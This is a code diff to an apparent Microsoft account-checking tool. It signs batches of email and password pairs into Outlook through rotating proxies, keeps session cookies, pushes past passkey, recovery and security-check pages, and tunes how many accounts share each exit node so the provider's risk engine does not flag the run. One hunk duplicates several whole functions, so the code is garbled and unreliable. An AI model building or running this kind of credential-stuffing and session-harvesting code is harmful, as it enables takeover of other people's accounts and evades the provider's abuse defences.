@@ -319,7 +319,10 @@ ON_RESULT
 `run_batch(on_result=...)` fires once per finished account with
 (email, status, detail, node). The page uses it to append to the run record as
 each account lands, so a stop or a reload leaves a resumable remainder instead
-of an empty screen.
+of an empty screen. The inspect bundle path is passed as a fifth positional
+argument so the results table can show the row's bundle folder without having
+to scan the debug root; a caller whose signature takes only four arguments
+keeps working through the TypeError fallback.
 
 TRACE
 -----
@@ -976,6 +979,26 @@ def pool_summary(lines, health=None):
             "avg": int((health or {}).get("avg_score") or 0)}
 
 
+def _endpoint_key(line):
+    """The host:port an egress actually exits through, or '' when unparsable.
+
+    A pool of 140 lines on one provider is often 4-5 distinct endpoints, and
+    two accounts in one run must not both look like "the 40th line" - what the
+    risk engine sees is the endpoint, not the line number. `accounts_per_proxy`
+    counts this set so its warn fires on the real exposure, not on a line count
+    that divides 26 by 140 and reads 0.2.
+    """
+    conf = parse_proxy(line)
+    if conf is not None:
+        return str(conf.get("server") or "").lower()
+    # Direct lines and anything that did not parse still count, so two direct
+    # entries are not folded into one egress.
+    raw = str(line or "").strip()
+    if not raw:
+        return ""
+    return raw if is_direct(raw) else _strip_tag(raw).lower()
+
+
 def probe_proxies(lines, timeout=GATE_PROBE_TIMEOUT, threads=GATE_PROBE_THREADS):
     """TCP reachability and latency per proxy. [(line, ok, note, ms)]."""
     items = [l for l in (lines or []) if not is_direct(l)]
@@ -1097,11 +1120,25 @@ def order_pool(lines, scores=None, direct_fallback=False):
 
 
 def accounts_per_proxy(account_count, pool):
-    """Accounts per usable node in one run. 0.0 when the pool is direct only."""
-    real = len([p for p in (pool or []) if not is_direct(p)])
-    if not real:
+    """Accounts per real egress in one run. 0.0 when the pool is direct only.
+
+    Counts UNIQUE host:port endpoints, not lines. A pool of 140 lines on one
+    provider with the same IP:port under different keys is one egress, not 140;
+    dividing 26 accounts by 140 lines gives 0.2 and never trips the
+    ACCOUNTS_PER_PROXY_WARN gate, even when the real answer is 5 accounts on
+    one exit node. The risk engine sees the exit node, so that is what the
+    division has to be over.
+    """
+    endpoints = set()
+    for p in (pool or []):
+        if is_direct(p):
+            continue
+        key = _endpoint_key(p)
+        if key:
+            endpoints.add(key)
+    if not endpoints:
         return 0.0
-    return float(account_count) / float(real)
+    return float(account_count) / float(len(endpoints))
 
 
 def _proxy_url(conf):
@@ -2093,6 +2130,21 @@ def _has_auth_cookie(ctx):
     return bool(names & AUTH_COOKIE_NAMES)
 
 
+def _has_sso_cookie(ctx):
+    """True only when __Host-MSAAUTHP is in the jar.
+
+    The SSO token is minted after the recovery nudge and after stay-signed-in.
+    A 2FA account that stopped at the factor never got it, so no mailbox proof
+    can succeed: OWA only answers interaction_required and lands on the
+    microsoft.com marketing page. The caller uses this to skip the wasted proof.
+    """
+    try:
+        names = {c.get("name") for c in ctx.cookies()}
+    except Exception:
+        return False
+    return "__Host-MSAAUTHP" in names
+
+
 def _goto_mailbox(page, t, budget_ms=30000):
     # _settle returns on a body signal while the POST is still navigating, and a
     # goto fired into that is superseded (ERR_ABORTED) on every single account.
@@ -2368,14 +2420,407 @@ def _login_once(page, email, password, mode, t, human=True):
         return "throttle", detail
 
     if status in ("valid", "twofa", "nudge", "passkey", "unknown"):
-        # A twofa account has no session: OWA can only answer
-        # interaction_required, so the proof gets a short leash and no
-        # interstitial retry. Everything else keeps both - there the mailbox is
-        # the decision.
+        # A twofa account has no session to prove: the password was accepted,
+        # the factor is outstanding, and __Host-MSAAUTHP is not minted until the
+        # factor is answered. OWA can only answer interaction_required and land
+        # on the microsoft.com marketing page - the proof cannot succeed, so it
+        # is skipped when the SSO cookie is absent. When the cookie IS present,
+        # the short twofa leash still runs because the session may be real.
         if status == "twofa":
+            try:
+                _ctx = page.context
+            except Exception:
+                _ctx = None
+            if _ctx is not None and not _has_sso_cookie(_ctx):
+                t("STEP", "twofa without __Host-MSAAUTHP - skipping the mailbox "
+                          "proof, it cannot open")
+                return "twofa", detail
             ok, why = _confirm_mailbox(page, t, MAIL_BUDGET_TWOFA, 0)
         else:
-            ok, why = _confirm_mailbox(page, t, MAIL_BUDGET, MAIL_INTERSTITIAL_RETRY)
+            ok, why = _confirm_mailbox(page, t, MAIL_BUDGET,
+                                       MAIL_INTERSTITIAL_RETRY)
+        if ok:
+            return "valid", detail + " / " + why
+        if status == "valid":
+            return "twofa", "password accepted, mailbox blocked: " + why
+        if status == "nudge":
+            return "nudge", "password accepted, mailbox blocked: " + why
+        if status == "passkey":
+            return "twofa", "passkey page held, mailbox blocked: " + why
+        return status, detail + " / mailbox: " + why
+
+    return status, detail
+
+
+def login(page, email, password, mode="block", trace=None, email_label="",
+          attempts=ATTEMPTS, human=True):
+    """Run the sign-in, retrying a rejection once. Returns (status, detail).
+
+    `throttle` is never retried: a retry is another attempt against a counter
+    that is already full.
+    """
+    def t(level, msg):
+        if callable(trace):
+            try:
+                trace(level, msg)
+            except Exception:
+                pass
+
+    attempts = max(1, int(attempts or 1))
+    status, detail = "error", ""
+    for n in range(1, attempts + 1):
+        if n > 1:
+            t("STEP", "--- attempt %d/%d on a fresh load ---" % (n, attempts))
+        status, detail = _login_once(page, email, password, mode, t, human)
+        if status not in ("invalid", "throttle"):
+            if n > 1:
+                detail = "%s (attempt %d)" % (detail, n)
+            return status, detail
+        if status == "throttle":
+            t("WARN", "attempt %d throttled - not retrying: %s" % (n, detail))
+            return status, detail
+        t("WARN", "attempt %d refused: %s" % (n, detail))
+    return "invalid", "%s (confirmed on %d attempts)" % (detail, attempts)
+
+
+_MAIL_MARKERS = ('[data-app-section="MailList"]', "#folderPaneHeaderBar",
+                 'button[aria-label="New mail"]', 'button[title="New mail"]',
+                 '[data-automationid="MailList"]')
+_MAIL_WORDS = ("inbox", "new mail", "folders")
+
+
+def _mail_marker(page):
+    for sel in _MAIL_MARKERS:
+        try:
+            loc = page.locator(sel).first
+            if loc.count() and loc.is_visible():
+                return sel
+        except Exception:
+            continue
+    body = _body(page)
+    for word in _MAIL_WORDS:
+        if word in body:
+            return "text:%s" % word
+    return None
+
+
+def _has_auth_cookie(ctx):
+    try:
+        names = {c.get("name") for c in ctx.cookies()}
+    except Exception:
+        return False
+    return bool(names & AUTH_COOKIE_NAMES)
+
+
+def _has_sso_cookie(ctx):
+    """True only when __Host-MSAAUTHP is in the jar.
+
+    The SSO token is minted after the recovery nudge and after stay-signed-in.
+    A 2FA account that stopped at the factor never got it, so no mailbox proof
+    can succeed: OWA only answers interaction_required and lands on the
+    microsoft.com marketing page. The caller uses this to skip the wasted proof.
+    """
+    try:
+        names = {c.get("name") for c in ctx.cookies()}
+    except Exception:
+        return False
+    return "__Host-MSAAUTHP" in names
+
+
+def _goto_mailbox(page, t, budget_ms=30000):
+    # _settle returns on a body signal while the POST is still navigating, and a
+    # goto fired into that is superseded (ERR_ABORTED) on every single account.
+    try:
+        page.wait_for_load_state("domcontentloaded", timeout=3000)
+    except Exception:
+        pass
+    time.sleep(0.4)
+    last = None
+    for n in range(1, MAIL_GOTO_TRIES + 1):
+        try:
+            page.goto(MS_MAIL_URL, wait_until="commit", timeout=budget_ms)
+            if n > 1:
+                t("OK", "mailbox goto succeeded on attempt %d" % n)
+            return True, None
+        except Exception as exc:
+            last = exc
+            aborted = "ERR_ABORTED" in str(exc)
+            if n == 1 and aborted:
+                t("NAV", "mailbox goto superseded the sign-in navigation, retrying")
+            else:
+                t("WARN", "mailbox goto %d/%d failed (%s%s)"
+                  % (n, MAIL_GOTO_TRIES, type(exc).__name__,
+                     ", aborted" if aborted else ""))
+            if n >= MAIL_GOTO_TRIES:
+                break
+            time.sleep(1.2 if aborted else 0.6)
+    return False, last
+
+
+def _confirm_mailbox(page, t, budget=MAIL_BUDGET, interstitial_retry=1):
+    t("NAV", "opening the mailbox to prove the session")
+    _probe(page, "mailbox-open", kind="signal", shot=False)
+    ok, exc = _goto_mailbox(page, t)
+    if not ok:
+        return False, "mailbox navigation failed: %s" % exc
+    end = time.time() + budget
+    stable_since = None
+    retried = 0
+    while time.time() < end:
+        url = (page.url or "").lower()
+        if _on_login_host(url):
+            t("BAD", "bounced back to sign-in")
+            _probe(page, "mailbox-bounce", kind="signal", shot=True)
+            return False, "bounced back to sign-in"
+        if _password_visible(page):
+            t("BAD", "password field on the mailbox URL")
+            _probe(page, "mailbox-password", kind="signal", shot=True)
+            return False, "bounced back to a password field"
+        if _on_interstitial(url):
+            _probe(page, "mailbox-interstitial", kind="signal", shot=True)
+            if retried < int(interstitial_retry or 0):
+                retried += 1
+                t("WARN", "landed on the microsoft.com interstitial - OWA silent "
+                          "auth did not complete, retrying the mail URL (%d/%d)"
+                  % (retried, interstitial_retry))
+                time.sleep(1.5)
+                ok2, _exc2 = _goto_mailbox(page, t)
+                if ok2:
+                    continue
+            t("BAD", "mailbox never loaded, stuck on the microsoft.com interstitial")
+            return False, "bounced to the microsoft.com interstitial"
+        if any(h in url for h in _SUCCESS_HOSTS):
+            mark = _mail_marker(page)
+            if mark:
+                if stable_since is None:
+                    stable_since = time.time()
+                    t("DOM", "mailbox marker: %s" % mark)
+                elif (time.time() - stable_since) >= MAIL_STABLE:
+                    try:
+                        ctx = page.context
+                    except Exception:
+                        ctx = None
+                    if ctx is not None and not _has_auth_cookie(ctx):
+                        t("WARN", "mailbox drew but carries no auth cookie")
+                    t("OK", "mailbox proven (%s, held %.1fs)" % (mark, MAIL_STABLE))
+                    _probe(page, "mailbox-proven", kind="outcome", shot=True)
+                    return True, "mailbox opened (%s)" % mark
+            else:
+                stable_since = None
+        time.sleep(0.5)
+    t("WARN", "mailbox did not settle")
+    _probe(page, "mailbox-timeout", kind="signal", shot=True)
+    return False, "mailbox did not load"
+
+
+# --------------------------------------------------------------------- the flow
+def _login_once(page, email, password, mode, t, human=True):
+    """One full sign-in. Returns (status, detail). Never raises."""
+    t("STEP", "mode=%s" % mode)
+    try:
+        page.goto(MS_LOGIN_URL, wait_until="domcontentloaded", timeout=45000)
+    except Exception as exc:
+        t("BAD", "login page unreachable: %s" % exc)
+        return "error", "could not open the login page: %s" % exc
+    t("NAV", "at %s" % page.url)
+    _probe(page, "landing")
+
+    if mode == "passkey":
+        ok = _virtual_authenticator(page.context, page)
+        t("STEP", "virtual authenticator: %s" % ("registered" if ok else "FAILED"))
+
+    email_sel, why = _await_email(page, t, EMAIL_BUDGET)
+    if not email_sel:
+        body = _body(page)
+        t("WARN", "no email field (%s); url=%s" % (why or "timeout", page.url))
+        if any(sig in body for sig in _NOACCT):
+            return "invalid", "no such account"
+        if any(sig in body for sig in _THROTTLE):
+            return "throttle", "throttled before the address step"
+        # secure BEFORE locked: the gate carries "unusual activity" too.
+        if any(sig in body for sig in _SECURE):
+            return "twofa", ("security check before the address step "
+                             "(url=%s)" % page.url)
+        if any(sig in body for sig in _LOCK):
+            return "locked", "locked or unusual activity before the address step"
+        if why == "passkey" or any(sig in body for sig in _PASSKEY):
+            t("WARN", "passkey screen before any input")
+            if not _wait_password(page, t, 15):
+                return "twofa", "passkey screen, no password field"
+            email_sel = None
+        elif why == "blank":
+            return "error", "blank login page - nothing painted (url=%s)" % page.url
+        elif why == "shell":
+            return "error", ("stuck on the account.live.com recovery shell "
+                             "(url=%s)" % page.url)
+        else:
+            return "error", "email field never appeared (url=%s)" % page.url
+    if email_sel:
+        t("DOM", "email field: %s" % email_sel)
+        if not _fill(page, email_sel, email, t, human):
+            return "error", "could not fill the address"
+        t("STEP", "address filled")
+        _probe(page, "address-filled")
+
+        took = None
+        for _ in range(2):
+            took = _click_escape(page, t, 1500)
+            if took:
+                break
+            time.sleep(0.4)
+        if took:
+            t("STEP", "passkey skipped by link")
+            if not _wait_password(page, t, 6):
+                t("WARN", "link did not land on a password field, pressing Next")
+                for sel in SEL_SUBMIT:
+                    try:
+                        page.click(sel, timeout=4000)
+                        t("CLICK", "next pressed after the link")
+                        break
+                    except Exception:
+                        continue
+        else:
+            t("STEP", "no escape link on this page, pressing Next")
+            if human:
+                _jitter(HUMAN_STEP)
+            for sel in SEL_SUBMIT:
+                try:
+                    page.click(sel, timeout=5000)
+                    t("CLICK", "next pressed")
+                    break
+                except Exception:
+                    continue
+        _probe(page, "after-next")
+
+    if not _wait_password(page, t, 30):
+        body = _body(page)
+        if any(sig in body for sig in _NOACCT):
+            return "invalid", "no such account"
+        if any(sig in body for sig in _THROTTLE):
+            return "throttle", "throttled - too many attempts, no password field"
+        if any(sig in body for sig in _SECURE):
+            return "twofa", "security check, no password field"
+        if any(sig in body for sig in _LOCK):
+            return "locked", "locked or unusual activity, no password field"
+        if any(sig in body for sig in _PASSKEY):
+            return "twofa", "passkey screen would not release a password field"
+        if any(h in (page.url or "").lower() for h in _SUCCESS_HOSTS):
+            return "valid", "already signed in"
+        return "error", "password field never appeared"
+
+    pw_sel = _password_visible(page)
+    if not pw_sel:
+        return "error", "password field vanished before it could be filled"
+    if not _fill(page, pw_sel, password, t, human):
+        return "error", "could not fill the password"
+    t("STEP", "password filled")
+    _probe(page, "password-filled")
+
+    if not _submit(page, t, pw_sel, human):
+        return "error", "could not submit the password"
+    _probe(page, "submitted")
+
+    token = _settle(page, t, 30)
+
+    recoveries = 0
+    while token == "passkey" and recoveries < PASSKEY_RECOVER:
+        recoveries += 1
+        t("WARN", "passkey page after the submit - recovery %d/%d"
+          % (recoveries, PASSKEY_RECOVER))
+        if not _wait_escape(page, t):
+            t("WARN", "no escape on the passkey page after %.0fs" % ESCAPE_WAIT)
+            break
+        if not _wait_password(page, t, 8):
+            t("WARN", "escape did not reach a password field")
+            break
+        again = _password_visible(page)
+        if not again or not _fill(page, again, password, t, human):
+            t("WARN", "could not re-enter the password")
+            break
+        _probe(page, "passkey-retry-%d" % recoveries, kind="signal")
+        if not _submit(page, t, again, human):
+            break
+        token = _settle(page, t, 30)
+
+    # The nudge comes FIRST: it is not a factor, the SSO token is behind it, and
+    # pressing it can reveal the security gate - which the old order never
+    # noticed, because the secure loop had already run.
+    if token == "nudge":
+        t("STEP", "recovery nudge - pressing through for the SSO token")
+        token = _nudge_forward(page, t)
+        t("STEP", "after the nudge: %s" % token)
+
+    # The security-info gate is one click from a proof picker - but the click has
+    # to actually move the page. _press_secure selects a proof, presses, and
+    # judges the press by a fingerprint, so a gate that re-renders itself is not
+    # mistaken for progress; _settle_secure ends the wait the moment the page
+    # stops changing instead of spending 30 s on it.
+    secure_rounds = 0
+    secure_held = False
+    while token == "secure" and secure_rounds < SECURE_RECOVER:
+        secure_rounds += 1
+        t("WARN", "security check page - pressing through %d/%d"
+          % (secure_rounds, SECURE_RECOVER))
+        if not _press_secure(page, t):
+            if secure_rounds < SECURE_RECOVER:
+                # The first press may only have rendered the proof list.
+                t("STEP", "another go from the same screen")
+                time.sleep(1.0)
+                continue
+            secure_held = True
+            t("WARN", "the security page held after %d press(es)" % secure_rounds)
+            break
+        token = _settle_secure(page, t)
+        t("STEP", "after the security check: %s" % token)
+        if token == "held":
+            secure_held = True
+            break
+        if token == "nudge":
+            t("STEP", "another nudge after the gate - pressing through")
+            token = _nudge_forward(page, t)
+            t("STEP", "after the second nudge: %s" % token)
+
+    t("STEP", "settled as %s" % token)
+
+    if token == "kmsi":
+        _press_yes(page, t)
+        time.sleep(1.5)
+
+    status, detail = _read_outcome(page, t)
+    if status == "secure":
+        status = "twofa"
+        if secure_held:
+            detail = ("security check held - identity verification demanded and "
+                      "the page did not advance")
+        else:
+            detail = "security check held - identity verification demanded"
+
+    t("STEP", "read as %s (%s)" % (status, detail))
+    _probe(page, "outcome-%s" % status, kind="outcome")
+
+    if status == "throttle":
+        return "throttle", detail
+
+    if status in ("valid", "twofa", "nudge", "passkey", "unknown"):
+        # A twofa account has no session to prove: the password was accepted,
+        # the factor is outstanding, and __Host-MSAAUTHP is not minted until the
+        # factor is answered. OWA can only answer interaction_required and land
+        # on the microsoft.com marketing page - the proof cannot succeed, so it
+        # is skipped when the SSO cookie is absent. When the cookie IS present,
+        # the short twofa leash still runs because the session may be real.
+        if status == "twofa":
+            try:
+                _ctx = page.context
+            except Exception:
+                _ctx = None
+            if _ctx is not None and not _has_sso_cookie(_ctx):
+                t("STEP", "twofa without __Host-MSAAUTHP - skipping the mailbox "
+                          "proof, it cannot open")
+                return "twofa", detail
+            ok, why = _confirm_mailbox(page, t, MAIL_BUDGET_TWOFA, 0)
+        else:
+            ok, why = _confirm_mailbox(page, t, MAIL_BUDGET,
+                                       MAIL_INTERSTITIAL_RETRY)
         if ok:
             return "valid", detail + " / " + why
         if status == "valid":
@@ -2528,7 +2973,10 @@ def run_batch(accounts, workers=2, proxies=None, mode="block", sticky=True,
     next account rather than idling behind its own slow neighbour.
 
     `on_result(email, status, detail, node)` fires once per finished account, so
-    the caller can keep a resumable record while the run is still going.
+    the caller can keep a resumable record while the run is still going. A
+    fifth positional argument - the inspect bundle folder, when one exists - is
+    passed too; a caller whose signature takes only four arguments keeps working
+    through the TypeError fallback.
     """
     accounts = [a for a in (accounts or []) if a and a[0]]
     if not accounts:
@@ -2602,6 +3050,22 @@ def run_batch(accounts, workers=2, proxies=None, mode="block", sticky=True,
         return {"email": accounts[i][0], "password": accounts[i][1],
                 "status": "error", "detail": detail, "cookies": [],
                 "storage_state": None, "files": {}, "inspect": "", "node": ""}
+
+    def _fire_result(row):
+        if not callable(on_result):
+            return
+        try:
+            on_result(row.get("email"), row.get("status"),
+                      row.get("detail"), row.get("node") or "",
+                      row.get("inspect") or "")
+        except TypeError:
+            try:
+                on_result(row.get("email"), row.get("status"),
+                          row.get("detail"), row.get("node") or "")
+            except Exception:
+                pass
+        except Exception:
+            pass
 
     def _run_account(pw, i):
         email, password = accounts[i]
@@ -2705,11 +3169,7 @@ def run_batch(accounts, workers=2, proxies=None, mode="block", sticky=True,
                                                             rec.shot_taken), email)
         t("STEP", "account %d done: %s in %.1fs"
           % (i + 1, row["status"], time.time() - started), email)
-        if callable(on_result):
-            try:
-                on_result(row["email"], row["status"], row["detail"], row["node"])
-            except Exception:
-                pass
+        _fire_result(row)
         return row
 
     def _work():
@@ -2729,12 +3189,7 @@ def run_batch(accounts, workers=2, proxies=None, mode="block", sticky=True,
                         row = _blank(i, "worker step died: %s: %s"
                                      % (type(exc).__name__, exc))
                         t("BAD", row["detail"], row["email"])
-                        if callable(on_result):
-                            try:
-                                on_result(row["email"], row["status"],
-                                          row["detail"], "")
-                            except Exception:
-                                pass
+                        _fire_result(row)
                     with lock:
                         results[i] = row
                         done[0] += 1
